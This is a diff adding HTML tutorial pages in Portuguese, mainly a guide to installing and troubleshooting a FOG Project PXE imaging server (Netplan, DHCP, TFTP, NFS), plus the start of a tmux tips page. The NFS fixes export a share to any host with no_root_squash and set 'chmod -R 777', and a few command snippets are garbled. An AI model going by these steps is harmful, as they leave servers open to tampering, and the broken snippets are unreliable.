+              <p>Ao optar por <strong>"N" (não ativar HTTPS)</strong> durante a instalação do FOG, o sistema é configurado para operar exclusivamente por meio do protocolo HTTP. Essa é uma prática aceitável em redes locais isoladas, onde o tráfego é restrito e não há exposição à internet. Contudo, é importante estar ciente de que <strong>alguns navegadores podem exibir alertas de segurança</strong>, e determinados recursos da interface Web podem ser limitados ou bloqueados.</p>
+              <p>Além disso, é comum ocorrerem <strong>erros de inicialização PXE</strong> quando o ambiente tenta utilizar <strong>HTTPS sem o devido suporte no servidor</strong>. Um dos erros mais recorrentes nesse contexto é:</p>
+            </div>
+
+            <section id="permission-denied">
+              <h3>4.4 Observação - Permission Denied</h3>
+              <p><strong>Permission denied (0216ea8f) — iPXE</strong></p>
+              <p>Esse erro geralmente é causado quando o iPXE tenta carregar arquivos via <code>https://</code> em um servidor que <strong>não possui SSL configurado corretamente</strong>, ou está utilizando um <strong>certificado inválido ou inexistente</strong>.</p>
+              <p>Durante a primeira instalação do FOG, foi selecionada a opção de uso com <strong>HTTP</strong>. No entanto, foi necessário <strong>reconfigurar manualmente</strong> o servidor para assegurar que todos os serviços (Apache, TFTP, DHCP e iPXE) estivessem devidamente alinhados para trabalhar com HTTP, eliminando chamadas incorretas ao protocolo HTTPS e, consequentemente, <strong>resolvendo erros de boot via rede</strong>.</p>
+              <blockquote>
+                <p>💡 <strong>Solução completa e alternativa com HTTPS:</strong><br>
+                  Consulte o tópico <strong>6.1 – Ativando HTTPS Manualmente</strong> ao final desta documentação, caso o uso de HTTPS se torne necessário futuramente.</p>
+              </blockquote>
+            </section>
+
+            <hr>
+
+            <section id="pos-instalacao">
+              <h2>4.5 Pós Instalação do FOG</h2>
+
+              <h3>4.6 Configuração do Netplan</h3>
+
+              <h4>4.6.1 O que é Netplan</h4>
+              <p>O Netplan é o gerenciador de rede padrão em versões modernas do Ubuntu (17.10+). Ele substitui o <code>/etc/network/interfaces</code> e funciona em conjunto com o <code>systemd-networkd</code> ou <code>NetworkManager</code>.</p>
+              <p><code>Netplan + systemd-networkd</code> → usado em servidores.<br>
+                <code>Netplan + NetworkManager</code> → usado em desktops com interface gráfica.
+              </p>
+
+              <h4>4.6.2 Netplan - Atribuição de IP Fixo no Ubuntu</h4>
+              <p>Atribuir um IP fixo no Ubuntu usando o Netplan é essencial para servidores como o FOG, onde é necessário que o endereço IP permaneça o mesmo após reinicializações, especialmente para DHCP, PXE e NFS funcionarem corretamente.</p>
+
+              <p><strong>Etapa 1 - Identificar nome da interface</strong></p>
+              <pre><code class="language-bash"># interface → Ex.: enp0s
+ip addr show</code></pre>
+
+              <p><strong>Etapa 2 - Arquivo de configuração .yaml</strong></p>
+              <pre><code class="language-bash">sudo nano /etc/netplan/01-network-manager-all.yaml</code></pre>
+
+              <p><strong>Etapa 3 - Substitua o conteúdo e ajuste o nome da interface:</strong></p>
+              <pre><code class="language-bash"># Let NetworkManager manage all devices on this system
+network:
+  version: 2
+  renderer: NetworkManager
+  ethernets:
+    enp0s:
+      dhcp4: no
+      addresses:
+        - 192.168.0.100/24
+      routes:
+        - to: 0.0.0.0/0
+          via: 192.168.0.100
+      nameservers:
+        addresses: [192.168.0.100]</code></pre>
+
+              <p><strong>Etapa 4 - Permissões do arquivo</strong></p>
+              <pre><code class="language-bash"># O Netplan exige que o YAML não seja legível por outros usuários
+sudo chmod 600 /etc/netplan/01-network-manager-all.yaml
+
+# Aplicar as mudanças
+sudo netplan apply
+
+# Desativar Wi-Fi (opcional, após instalação)
+
+# Como a rede é isolada, desligue a interface wireless
+nmcli radio wifi off</code></pre>
+              <blockquote>
+                <p>Ao final desse passo, o servidor passou a ter IP fixo <strong>192.168.0.100</strong> na interface <strong>enp0s31f6</strong> e nenhuma outra rota externa (internet).</p>
+              </blockquote>
+            </section>
+
+            <hr>
+
+            <section id="fogsettings">
+              <h2>5. Ajuste do Arquivo .fogsettings</h2>
+              <p>O arquivo <code>/opt/fog/.fogsettings</code> armazena as configurações básicas do FOG (IPs, faixa de DHCP, caminho de imagens etc). É necessário atualizar para refletir a nova rede 192.168.0.0/24:</p>
+
+              <h3>5.1 Configuração do .fogsettings</h3>
+              <pre><code class="language-bash">sudo nano /opt/fog/.fogsettings</code></pre>
+
+              <h3>5.2 Substuição de IPs anteriores (10.14.103.x) pelos novos (192.168.0.x)</h3>
+              <pre><code class="language-bash"># Antes: 
+ipaddress='10.14.103.57' startrange='10.14.103.10'
+endrange='10.14.103.254'
+
+# Depois: 
+ipaddress='192.168.0.100'
+startrange='192.168.0.10' endrange='192.168.0.254'</code></pre>
+
+              <h3>5.3 Configuração do TFTP</h3>
+              <h4>5.3.1 O que é TFTP</h4>
+              <p><strong>TFTP (Trivial File Transfer Protocol)</strong> é um protocolo de transferência de arquivos simples, leve e sem autenticação, geralmente usado para:</p>
+              <ul>
+                <li>➡️ Boot pela rede (PXE boot)</li>
+                <li>➡️ Enviar/receber arquivos entre máquinas locais</li>
+                <li>➡️ Configurar dispositivos de rede (switches, roteadores etc.)</li>
+                <li>➡️ Clonagem de sistemas via FOG ou Clonezilla</li>
+              </ul>
+
+              <h4>5.3.2 Como funciona o TFTP?</h4>
+              <ul>
+                <li>➡️ Usa UDP na porta 69 (diferente do FTP que usa TCP).</li>
+                <li>➡️ Não tem login nem senha.</li>
+                <li>➡️ Só permite operações básicas de leitura e gravação.</li>
+                <li>➡️ Transferência direta, ideal para arquivos pequenos e rápidos (como bootloaders, kernels PXE).</li>
+              </ul>
+
+              <h4>5.3.3 Ajuste Manual no TFTP</h4>
+              <p>Configuração do arquivo de boot do <strong>iPXE</strong>:</p>
+              <pre><code class="language-bash">sudo nano /tftpboot/default.ipxe</code></pre>
+              <p>Certifique-se de que a linha que define o IP do FOG (set fog-ip) aponte para 192.168.0.100.</p>
+              <pre><code class="language-bash"># Exemplo: 
+ipxe #!ipxe set fog-ip 192.168.0.100 
+kernel http:// 192.168.0.100/fog/service/ipxe/boot.php boot </code></pre>
+              <p>Se ainda houvesse algum resquício apontando para o IP antigo (10.14.103.57), substituímos manualmente por 192.168.0.100.</p>
+            </section>
+
+            <hr>
+
+            <section id="isc-dhcp">
+              <h2>6 Configuração do ISC DHCP Server</h2>
+
+              <h3>6.1 O que é o ISC DHCP Server?</h3>
+              <p><strong>ISC DHCP Server</strong> é um servidor DHCP de código aberto, criado pela Internet Systems Consortium (ISC). Ele é responsável por:</p>
+              <ul>
+                <li>➡️ Distribuir IPs automaticamente para dispositivos em uma rede (clientes).</li>
+                <li>➡️ Fornecer outras configurações de rede, como gateway, DNS e arquivos de boot PXE.</li>
+              </ul>
+
+              <h3>6.2 O que o DHCP faz?</h3>
+              <p>Em uma rede de computadores, a comunicação eficiente entre dispositivos depende de uma configuração de rede correta, e um dos principais responsáveis por essa tarefa é o <strong>DHCP</strong>, sigla para Dynamic Host Configuration Protocol. Trata-se de um protocolo fundamental que automatiza a atribuição de parâmetros de rede, como endereços IP, máscaras de sub-rede, gateways e servidores DNS. Sem o DHCP, cada dispositivo precisaria ser configurado manualmente, o que seria inviável em ambientes maiores ou dinâmicos.</p>
+              <p>Quando um dispositivo, como um notebook ou PC, é conectado a uma rede local, ele ainda não possui um endereço IP definido. Nesse momento, ele emite um broadcast solicitando as informações necessárias para se comunicar com os demais dispositivos da rede. Essa solicitação é recebida por um servidor DHCP, cuja função é fornecer automaticamente os dados de configuração de rede.</p>
+              <p>O servidor, então, responde atribuindo ao cliente um endereço IP disponível dentro de uma faixa predefinida (conhecida como range), bem como a <strong>máscara de sub-rede</strong>, o <strong>gateway padrão</strong> (usado para comunicação externa) e os <strong>servidores DNS</strong>, que permitem resolver nomes de domínio em endereços IP.</p>
+              <p>Em redes que utilizam boot <strong>via rede (PXE)</strong>, o DHCP ainda tem um papel adicional: ele informa o nome do arquivo de inicialização PXE, que será baixado pelo cliente através de <strong>TFTP (Trivial File Transfer Protocol)</strong>. Essa funcionalidade é essencial em ambientes de clonagem de sistemas, como o que ocorre com o FOG Project, onde esta sequência automatizada permite iniciar um sistema operacional diretamente pela rede, sem depender de mídias físicas.</p>
+              <p>Portanto, o DHCP não apenas simplifica a administração da rede, como também viabiliza soluções de automação e manutenção em larga escala, provando-se indispensável em qualquer infraestrutura moderna.</p>
+
+              <h3>6.3 Configuração do ISC DHCP Server</h3>
+              <p>Definir a interface na qual o DHCP deve atuar</p>
+              <pre><code class="language-bash">sudo nano /etc/default/isc-dhcp-server</code></pre>
+              <p>Altere a linha: <code>INTERFACESv4="enp0s31f6"</code></p>
+              <p>Conferir o bloco de sub-rede em <code>/etc/dhcp/dhcpd.conf</code></p>
+              <pre><code class="language-bash">subnet 192.168.0.0 netmask 255.255.255.0{
+    option subnet-mask 255.255.255.0;
+    range dynamic-bootp 192.168.0.100 192.168.0.200;
+    default-lease-time 21600;
+    max-lease-time 43200;
+    option routers 192.168.0.100;
+    option domain-name-servers 192.168.0.100;
+    next-server 192.168.0.100;
+}</code></pre>
+            </section>
+
+            <hr>
+
+            <section id="reiniciar-servicos">
+              <h2>7 Reiniciar serviços</h2>
+              <blockquote>
+                <p><code>sudo systemctl restart isc-dhcp-server</code><br>
+                  <code>sudo systemctl restart apache2</code><br>
+                  <code>sudo systemctl restart mysql</code><br>
+                  <code>sudo systemctl restart php8.*-fpm</code><br>
+                  <code>sudo systemctl restart tftpd-hpa</code>
+                </p>
+              </blockquote>
+              <pre><code class="language-bash"># Oneline
+sudo systemctl restart isc-dhcp-server sudo systemctl
+restart tftpd-hpa sudo systemctl restart apache2 sudo
+systemctl restart mysql</code></pre>
+            </section>
+
+            <hr>
+
+            <section id="gerenciamento-armazenamento">
+              <h2>8. Gerenciamento de Armazenamento: Nodes, HDs e Disco Principal</h2>
+
+              <h3><strong>8.1 O que são Storage Nodes no FOG?</strong></h3>
+              <p>No FOG Project, um Storage Node é qualquer máquina (geralmente um servidor ou computador na mesma rede) que pode armazenar imagens de sistemas operacionais capturadas ou distribuídas.</p>
+              <p>O node principal <strong>(DefaultMember)</strong> é aquele que centraliza a maioria das operações, como captura e deploy.</p>
+              <p>Nodes adicionais ajudam a balancear a carga de rede e armazenamento em ambientes maiores (por exemplo, laboratórios com muitas máquinas ou múltiplos blocos).</p>
+
+              <h3><strong>8.2 Como adicionar HDs a um Node</strong></h3>
+              <p>Caso o seu servidor FOG tenha mais de um HD físico (ou partições extras), é possível usá-los para expandir a capacidade de armazenamento. Passo a passo de como configurar os HDs usando o GUI do Ubuntu (recomendo):</p>
+              <blockquote>
+                <p><strong>Configurações do Servidor:</strong><br>
+                  2 HDs de 1TB cada (imagens) (ex: /dev/sda e /dev/sdb);<br>
+                  1 Nvme de 512GB (sistema) (Ubuntu Desktop 22.04 LTS)</p>
+              </blockquote>
+              <p><strong>Etapas de instalação:</strong></p>
+              <ol>
+                <li>Inicie a instalação do Ubuntu normalmente</li>
+                <li>Escolha a opção de Instalação Avançada</li>
+                <li>Identifique os discos <code>/dev/sda</code> e <code>/dev/sdb</code></li>
+              </ol>
+
+              <h3>8.3 Configuração do Node Principal e Disco 2 no FOG</h3>
+              <p>Após o acesso à interface web do FOG, seguimos com a configuração inicial dos nós de armazenamento.</p>
+              <p>Na tela principal do FOG, é possível notar que o node principal ainda não está configurado. Precisamos realizar essa configuração para vinculá-lo corretamente ao nosso servidor de arquivos.</p>
+              <p>Em seguida, também será necessário configurar o segundo disco (Disco 2), geralmente disponível no mesmo menu onde definimos as opções do node principal. Esse segundo disco poderá ser utilizado como armazenamento adicional para imagens do sistema, otimizando a estrutura de repositório do FOG.</p>
+
+              <p><strong>Etapa 1 – Verificar o Node Principal</strong></p>
+              <p>Na tela principal do FOG, observe que o <strong>node de armazenamento principal</strong> ainda não está configurado corretamente.</p>
+              <blockquote>
+                <p>Isso significa que o FOG ainda <strong>não reconhece o diretório padrão de armazenamento de imagens</strong>.</p>
+              </blockquote>
+              <p>Para configurar:</p>
+              <ol>
+                <li>Acesse o menu: <code>FOG Configuration</code> → <code>Storage Management</code></li>
+                <li>Selecione o node listado (geralmente com o nome do servidor).</li>
+                <li>Edite os campos principais:
+                  <ul>
+                    <li><strong>Storage Node Name:</strong> nome identificador do node</li>
+                    <li><strong>Storage Node IP:</strong> IP do servidor FOG (ex: <code>192.168.0.100</code>)</li>
+                    <li><strong>Image Location:</strong> <code>/images</code></li>
+                    <li><strong>Interface:</strong> <code>eth0</code> ou a interface de rede configurada</li>
+                    <li>Marque a opção: <code>Is Master Node</code></li>
+                  </ul>
+                </li>
+                <li>Clique em <strong>Update</strong> para salvar.</li>
+              </ol>
+
+              <h3>8.4 Configurar o Disco 2 (armazenamento adicional)</h3>
+              <p>Como o segundo disco já foi <strong>particionado e montado</strong> durante a instalação do sistema, não é necessário utilizar comandos no terminal.</p>
+              <p>Para integrá-lo ao FOG:</p>
+              <ol>
+                <li>Acesse novamente o menu: <code>FOG Configuration</code> → <code>Storage Management</code></li>
+                <li>Clique em <strong>Add Storage Node</strong> para adicionar um novo node.</li>
+                <li>Preencha as informações:
+                  <ul>
+                    <li><strong>Name:</strong> <code>images2</code> ou outro identificador</li>
+                    <li><strong>IP Address:</strong> o IP do servidor</li>
+                    <li><strong>Image Location:</strong> <code>/images2</code> (caminho usado durante a instalação)</li>
+                    <li>Desmarque a opção <code>Is Master Node</code> (se for apenas armazenamento adicional)</li>
+                  </ul>
+                </li>
+                <li>Clique em <strong>Add Storage Node</strong> para finalizar.</li>
+              </ol>
+              <p>Com isso, o servidor FOG estará utilizando:</p>
+              <ul>
+                <li>O node principal (<code>/images</code>) para armazenar e gerenciar as imagens.</li>
+                <li>Um segundo volume (<code>/images2</code>) como espaço extra de armazenamento.</li>
+              </ul>
+            </section>
+
+            <hr>
+
+            <section id="problemas-solucoes">
+              <h2>9. Problemas e Soluções do FOG Project</h2>
+
+              <h3>9.1 Erro de Certificado HTTPS</h3>
+              <p>Durante o boot via PXE, a seguinte mensagem de erro era exibida:</p>
+              <pre><code class="language-bash">Could not boot: Permission denied (https://ipxe.org/0216ea8f)
+Chainloading failed</code></pre>
+              <p>Esse é um problema causado pelo uso de HTTPS sem suporte adequado, a principal causa desse erro no FOG é tentar usar https:// em um ambiente onde: o servidor FOG não tem SSL configurado (certificado inválido ou inexistente).</p>
+              <blockquote>
+                <p>Na primeira instalação do FOG, selecionei a opção de uso com protocolo HTTP. No entanto, foi necessário reconfigurar o servidor para garantir que todos os serviços estivessem corretamente ajustados para operar com HTTP, evitando erros de boot relacionados ao uso indevido de HTTPS, como o erro Permission denied (0216ea8f) no iPXE.</p>
+              </blockquote>
+
+              <h4><strong>Solução:</strong> Reinstalação do FOG Project</h4>
+              <p>Clone do repositório do FOG:</p>
+              <pre><code class="language-bash">git clone https://github.com/FOGProject/fogproject.git</code></pre>
+              <p>Acesso ao diretório:</p>
+              <pre><code class="language-bash">cd fogproject/bin</code></pre>
+              <p>Instalação com:</p>
+              <pre><code class="language-bash">sudo ./installfog.sh</code></pre>
+
+              <h3>9.2 Erro "Permission Denied" e Falha de Montagem no FOG</h3>
+              <p>O cliente PXE (que está tentando baixar a imagem pelo FOG) não consegue montar o diretório NFS /images2 que está hospedado no servidor 192.168.0.100. O erro “Permission denied” indica que o servidor FOG não está permitindo a conexão NFS por algum motivo.</p>
+              <pre><code>Reason: mount: mounting 192.168.0.100:/images2 on /images failed: Permission denied
+Could not mount mount point, check if /mnt/check exists (/bin/fog.download)
+Error trying to send notification: Invalid MAC Address!</code></pre>
+
+              <h4>9.2.1. Verifique o arquivo de exportação NFS</h4>
+              <p>Abra o arquivo:</p>
+              <pre><code class="language-bash">sudo nano /etc/exports</code></pre>
+              <p>Procure por uma linha parecida com:</p>
+              <pre><code class="language-bash">/images2 *(rw,sync,no_wdelay,no_root_squash,insecure,no_subtree_check)
+
+# Se não existir ou estiver incorreta, adicione ou corrija.</code></pre>
+              <p><img src="https://hackmd.io/_uploads/B1cLpXVBee.png" alt="Captura de tela de 2025-07-03 11-49-19"></p>
+              <p>Salve e depois recarregue o serviço:</p>
+              <pre><code class="language-bash">sudo exportfs -r</code></pre>
+
+              <h4>9.2.2 Verifique as permissões da pasta <code>/images2</code></h4>
+              <p>O FOG precisa de permissões completas na pasta:</p>
+              <pre><code class="language-bash">sudo chown -R fogproject:fogproject /images2
+sudo chmod -R 777 /images2</code></pre>
+              <p>Se necessário, descubra o usuário com:</p>
+              <pre><code class="language-bash">ps aux | grep fog</code></pre>
+
+              <h4>9.2.3. Verifique se o NFS está rodando</h4>
+              <p>Confirme com:</p>
+              <pre><code class="language-bash">sudo systemctl status nfs-kernel-server</code></pre>
+              <p>Se estiver inativo:</p>
+              <pre><code class="language-bash">sudo systemctl start nfs-kernel-server
+sudo systemctl enable nfs-kernel-server</code></pre>
+
+              <h4>9.2.4. Teste o acesso NFS de outra máquina</h4>
+              <p>Em um cliente Linux:</p>
+              <pre><code class="language-bash">sudo mount 192.168.0.100:/images2 /mnt</code></pre>
+              <p>Se falhar, o erro está no servidor.</p>
+
+              <h4>9.2.5. Subpastas obrigatórias ausentes</h4>
+              <p>O diretório <code>/images2</code> deve conter ao menos:</p>
+              <pre><code class="language-bash">sudo mkdir -p /images2/dev /images2/postdownloadscripts
+sudo chown -R fogproject:fogproject /images2
+sudo chmod -R 777 /images2</code></pre>
+
+              <h4>9.2.6. Configuração incorreta no painel do FOG</h4>
+              <p>Acesse via navegador:</p>
+              <p><code>FOG Configuration > Storage Management > DefaultMember</code></p>
+              <p>Atualize:</p>
+              <ul>
+                <li><strong>Image Location</strong>: <code>/images2</code></li>
+                <li><strong>FTP Path</strong>: <code>/images2</code></li>
+                <li><strong>IP Address</strong>: <code>192.168.0.100</code></li>
+                <li><strong>Username</strong>: <code>fog</code></li>
+                <li><strong>Password</strong>: (preenchido)</li>
+              </ul>
+
+              <hr>
+
+              <h4>9.2.7. ✅ Checklist Final</h4>
+              <table>
+                <thead>
+                  <tr>
+                    <th>Verificação</th>
+                    <th>Status</th>
+                  </tr>
+                </thead>
+                <tbody>
+                  <tr>
+                    <td><code>/etc/exports</code> correto</td>
+                    <td>✅</td>
+                  </tr>
+                  <tr>
+                    <td><code>exportfs -r</code> sem erros</td>
+                    <td>✅</td>
+                  </tr>
+                  <tr>
+                    <td>Permissões corretas em <code>/images2</code></td>
+                    <td>✅</td>
+                  </tr>
+                  <tr>
+                    <td>Subpastas criadas (<code>dev</code>, etc.)</td>
+                    <td>✅</td>
+                  </tr>
+                  <tr>
+                    <td>FOG Storage Node atualizado</td>
+                    <td>✅</td>
+                  </tr>
+                  <tr>
+                    <td>MAC do cliente cadastrado</td>
+                    <td>✅</td>
+                  </tr>
+                  <tr>
+                    <td>Cliente PXE inicializa sem erro</td>
+                    <td>✅</td>
+                  </tr>
+                </tbody>
+              </table>
+
+              <h4>9.2.8. Reinicie os serviços</h4>
+              <pre><code class="language-bash">sudo exportfs -r
+sudo systemctl restart nfs-kernel-server
+sudo systemctl restart apache2</code></pre>
+
+              <hr>
+
+              <h3>9.3. Por que uma porta do switch fica limitada a 100 Mbps?</h3>
+
+              <h4>9.3.1. Problema</h4>
+              <p>Você percebeu que:</p>
+              <ul>
+                <li><strong>Porta 1</strong> do switch está limitada a <strong>100 Mbps</strong></li>
+                <li><strong>Porta 2</strong> funciona normalmente com <strong>1000 Mbps (1 Gbps)</strong></li>
+              </ul>
+
+              <h4>9.3.2. Por que isso acontece?</h4>
+              <p>A limitação geralmente <strong>não está no switch</strong>, mas sim na <strong>negociação de velocidade</strong> entre o switch e o dispositivo conectado. Veja as causas mais comuns:</p>
+
+              <h4>9.3.3. Cabo de rede inadequado ou danificado</h4>
+              <ul>
+                <li><strong>Cabos CAT5 antigos</strong> → só suportam até <strong>100 Mbps</strong>.</li>
+                <li>Para <strong>1 Gbps</strong>, o mínimo recomendado é:
+                  <ul>
+                    <li><strong>CAT5e</strong></li>
+                    <li><strong>CAT6</strong></li>
+                  </ul>
+                </li>
+                <li>Cabos danificados ou com fios rompidos <strong>negociam apenas 100 Mbps</strong> como fallback.</li>
+              </ul>
+
+              <h4>9.3.4. Dispositivo conectado limitado</h4>
+              <ul>
+                <li>O equipamento conectado à porta 1 pode <strong>suportar apenas 100 Mbps</strong>.</li>
+                <li>Ou a <strong>placa de rede</strong> está configurada para forçar <strong>100 Mbps</strong>, ao invés de <strong>Auto negociação</strong>.</li>
+              </ul>
+
+              <h4>9.3.5. Problemas nos pinos do conector RJ45</h4>
+              <ul>
+                <li>Conexão <strong>Gigabit (1 Gbps)</strong> usa <strong>todos os 8 fios</strong> do cabo.</li>
+                <li>Conexão <strong>100 Mbps</strong> usa apenas <strong>4 fios</strong>.</li>
+                <li>Fios mal conectados ou rompidos → apenas 100 Mbps negociado.</li>
+              </ul>
+
+              <h4>9.3.6. Configuração manual no switch ou host</h4>
+              <ul>
+                <li>A porta 1 do switch pode estar <strong>configurada manualmente</strong> para 100 Mbps.</li>
+                <li>Verifique no painel do switch se está como <strong>"Auto" (negociação automática)</strong>.</li>
+              </ul>
+
+              <h4>9.3.7. Como testar e corrigir</h4>
+              <ol>
+                <li><strong>Troque o cabo da porta 1</strong> por um novo <strong>CAT5e ou CAT6</strong>.</li>
+                <li><strong>Teste o mesmo equipamento</strong> conectado na porta 2 (1 Gbps) para ver se o problema persiste.</li>
+                <li>Acesse o <strong>painel de gerenciamento do switch Dell</strong> e verifique se a <strong>porta 1 está em modo Auto negotiation</strong>.</li>
+                <li>No <strong>computador/dispositivo conectado</strong>, vá até as <strong>configurações da placa de rede</strong> e:
+                  <ul>
+                    <li>Verifique se a velocidade está configurada como <strong>"Auto negociação"</strong>.</li>
+                    <li>Ou force manualmente para <strong>"1 Gbps Full Duplex"</strong> (se disponível).</li>
+                  </ul>
+                </li>
+              </ol>
+            </section>
+
+            <hr>
+
+            <section id="dica-final">
+              <h3>Dica final</h3>
+              <p>Se alterar o diretório de imagens (<code>/images</code> → <code>/images2</code>), <strong>atualize no painel web do FOG e nas permissões do sistema</strong>.</p>
+            </section>
+
+            <div class="mt-8 pt-6 border-t border-gray-200">
+              <h3 class="text-lg font-semibold mb-4">Comentários</h3>
+              <div id="comments-section" class="space-y-4">
+                <div class="bg-gray-50 p-4 rounded-lg">
+                  <p class="text-gray-500 text-sm">Nenhum comentário ainda. Seja o primeiro a comentar!</p>
+                </div>
+              </div>
+              <form id="comment-form" class="mt-6">
+                <div class="mb-4">
+                  <label for="comment-name" class="block text-sm font-medium text-gray-700 mb-1">Nome</label>
+                  <input type="text" id="comment-name" class="w-full px-4 py-2 border border-gray-300 rounded-md focus:ring-2 focus:ring-indigo-500 focus:border-indigo-500 bg-white text-gray-900">
+                </div>
+                <div class="mb-4">
+                  <label for="comment-text" class="block text-sm font-medium text-gray-700 mb-1">Comentário</label>
+                  <textarea id="comment-text" rows="3" class="w-full px-4 py-2 border border-gray-300 rounded-md focus:ring-2 focus:ring-indigo-500 focus:border-indigo-500 bg-white text-gray-900"></textarea>
+                </div>
+                <button type="submit" class="bg-indigo-600 hover:bg-indigo-700 text-white font-medium py-2 px-4 rounded-md transition-colors">
+                  Enviar Comentário
+                </button>
+              </form>
+            </div>
+          </article>
+        </div>
+      </div>
+    </template>
+
+    <template id="page-tips-tmux">
+      <div class="page-content p-6 md:p-10">
+        <div class="max-w-4xl mx-auto">
+          <nav class="flex mb-6 text-sm text-gray-500">
+            <a href="#tips" class="nav-link hover:text-indigo-600">Dicas</a>
+            <span class="mx-2">/</span>
+            <span>Gerenciando janelas com `tmux`</span>
+          </nav>
+
+          <article class="prose max-w-2xl mx-auto">
+            <header class="mb-8">
+              <h1 class="text-3xl md:text-4xl font-bold mb-4">Gerenciando janelas com `tmux`: Produtividade no Terminal</h1>
+              <div class="flex items-center text-sm text-gray-500">
+                <span>Publicado em 22 de Abril, 2023</span>
+                <span class="mx-2">•</span>
+                <span>8 min de leitura</span>
+              </div>
+            </header>
+
+            <div class="article-actions flex justify-between items-center mb-8 py-4 border-t border-b border-gray-200">
+              <div class="flex items-center space-x-4">
+                <button id="reading-mode-toggle" class="flex items-center text-sm text-gray-500 hover:text-indigo-600">
+                  <i data-lucide="book-open" class="w-4 h-4 mr-1"></i>
+                  Modo leitura
+                </button>
+                <button id="favorite-article" class="favorite-btn flex items-center text-sm text-gray-500 hover:text-yellow-500" data-article-id="tips-tmux">
+                  <i data-lucide="star" class="w-4 h-4 mr-1"></i>
+                  Favoritar
+                </button>
+              </div>
+              <div class="flex items-center space-x-2">
+                <button class="social-share-btn text-gray-500 hover:text-blue-600" data-network="twitter">
+                  <i class="fab fa-twitter"></i>
+                </button>
+                <button class="social-share-btn text-gray-500 hover:text-blue-800" data-network="linkedin">
+                  <i class="fab fa-linkedin"></i>
+                </button>
+                <button class="social-share-btn text-gray-500 hover:text-gray-800" data-network="copy">
+                  <i data-lucide="link" class="w-4 h-4"></i>
+                </button>
+              </div>
+            </div>
+
+            <p>Se você trabalha frequentemente com servidores remotos ou passa muito tempo no terminal, o `tmux` pode revolucionar seu fluxo de trabalho. Esta poderosa ferramenta permite gerenciar múltiplas sessões de terminal, mantendo seus processos ativos mesmo quando a conexão é interrompida.</p>
+
+            <h2>O que é tmux?</h2>
+            <p>O `tmux` (Terminal Multiplexer) é um software que permite criar e gerenciar várias sessões de terminal dentro de uma única janela. Ele é especialmente útil para:</p>
+
+            <ul>
+              <li>Manter processos rodando mesmo após desconexão</li>
+              <li>Organizar múltiplos terminais em painéis</li>
+              <li>Trabalhar de forma mais eficiente em servidores remotos</li>
+              <li>Personalizar seu ambiente de terminal</li>
+            </ul>
+
+            <h2>Instalação</h2>
+            <p>Instale o tmux em sistemas baseados em Debian/Ubuntu:</p>
+
+            <div class="code-block-wrapper">
+              <pre><code class="language-bash">sudo apt install tmux</code></pre>
+              <button class="copy-btn">Copiar</button>
+            </div>
+
+            <p>Para sistemas baseados em RHEL/CentOS:</p>
+            <div class="code-block-wrapper">
+              <pre><code class="language-bash">sudo yum install tmux</code></pre>
+              <button class="copy-btn">Copiar</button>
+            </div>
+
+            <h2>Conceitos Básicos</h2>
+            <p>O tmux trabalha com três conceitos principais:</p>
+
+            <ul>
+              <li><strong>Sessions</strong>: Uma sessão é um container que pode conter várias janelas</li>
+              <li><strong>Windows</strong>: Janelas são como abas em um navegador, dentro de uma sessão</li>
+              <li><strong>Panes</strong>: Painéis são divisões dentro de uma janela, permitindo ver vários terminais simultaneamente</li>
+            </ul>
+
+            <h2>Comandos Essenciais</h2>
+            <p>Todos os comandos do tmux começam com um prefixo (por padrão <code>Ctrl+b</code>), seguido por uma tecla de comando.</p>
+
+            <h3>Gerenciamento de Sessões</h3>
+            <table>
+              <thead>
+                <tr>
+                  <th>Comando</th>
+                  <th>Ação</th>
+                </tr>
+              </thead>
+              <tbody>
+                <tr>
+                  <td><code>tmux new -s nome_sessao</code></td>
+                  <td>Criar uma nova sessão com nome</td>
+                </tr>
+                <tr>
+                  <td><code>tmux ls</code></td>
+                  <td>Listar sessões ativas</td>
+                </tr>
+                <tr>
+                  <td><code>tmux attach -t nome_sessao</code></td>
+                  <td>Conectar a uma sessão existente</td>
+                </tr>
+                <tr>
+                  <td><code>Prefix + d</code></td>
+                  <td>Desconectar da sessão atual (sem fechar)</td>
+                </tr>
+              </tbody>
+            </table>
+
+            <h3>Gerenciamento de Janelas</h3>
+            <table>
+              <thead>
+                <tr>
+                  <th>Comando</th>
+                  <th>Ação</th>
+                </tr>
+              </thead>
+              <tbody>
+                <tr>
+                  <td><code>Prefix + c</code></td>
+                  <td>Criar nova janela</td>
+                </tr>
+                <tr>
+                  <td><code>Prefix + n</code></td>
+                  <td>Ir para próxima janela</td>
+                </tr>
+                <tr>
+                  <td><code>Prefix + p</code></td>
+                  <td>Ir para janela anterior</td>
+                </tr>
+                <tr>
+                  <td><code>Prefix + ,</code></td>
+                  <td>Renomear janela atual</td>
+                </tr>
+                <tr>
+                  <td><code>Prefix + &</code></td>
+                  <td>Fechar janela atual</td>
+                </tr>
+              </tbody>
+            </table>
+
+            <h3>Gerenciamento de Painéis</h3>
+            <table>
+              <thead>
+                <tr>
+                  <th>Comando</th>
+                  <th>Ação</th>
+                </tr>
+              </thead>
+              <tbody>
+                <tr>
+                  <td><code>Prefix + %</code></td>
+                  <td>Dividir painel verticalmente</td>
+                </tr>
+                <tr>
+                  <td><code>Prefix + "</code></td>
+                  <td>Dividir painel horizontalmente</td>
+                </tr>
+                <tr>
+                  <td><code>Prefix + setas</code></td>
+                  <td>Navegar entre painéis</td>
+                </tr>
+                <tr>
+                  <td><code>Prefix + x</code></td>
+                  <td>Fechar painel atual</td>
+                </tr>
+                <tr>
+                  <td><code>Prefix + z</code></td>
+                  <td>Maximizar/restaurar painel atual</td>
+                </tr>
+              </tbody>
+            </table>
+
+            <h2>Configuração Personalizada</h2>
+            <p>Crie um arquivo <code>~/.tmux.conf</code> para personalizar o tmux. Aqui está um exemplo de configuração útil:</p>
+
+            <div class="code-block-wrapper">
+              <pre><code class="language-shell"># Definir prefixo para Ctrl-a (mais fácil de alcançar)
+unbind C-b
+set -g prefix C-a
+bind C-a send-prefix
+
+# Renumerar janelas automaticamente
+set -g renumber-windows on
+
+# Habilitar mouse
+set -g mouse on
+
+# Cores
+set -g default-terminal "screen-256color"
+
+# Atalhos personalizados
+bind | split-window -h
+bind - split-window -v
+unbind '"'
+unbind %
+
+# Atalho para recarregar configuração
+bind r source-file ~/.tmux.conf \; display "Config recarregada!"</code></pre>
+              <button class="copy-btn">Copiar</button>
+            </div>
+
+            <h2>Dicas de Produtividade</h2>
+            <ul>
+              <li>Use sessões nomeadas para diferentes projetos (<code>tmux new -s projetoX</code>)</li>
+              <li>Mantenha uma sessão para monitoramento do sistema com painéis para <code>htop</code>, <code>journalctl -f</code>, etc.</li>
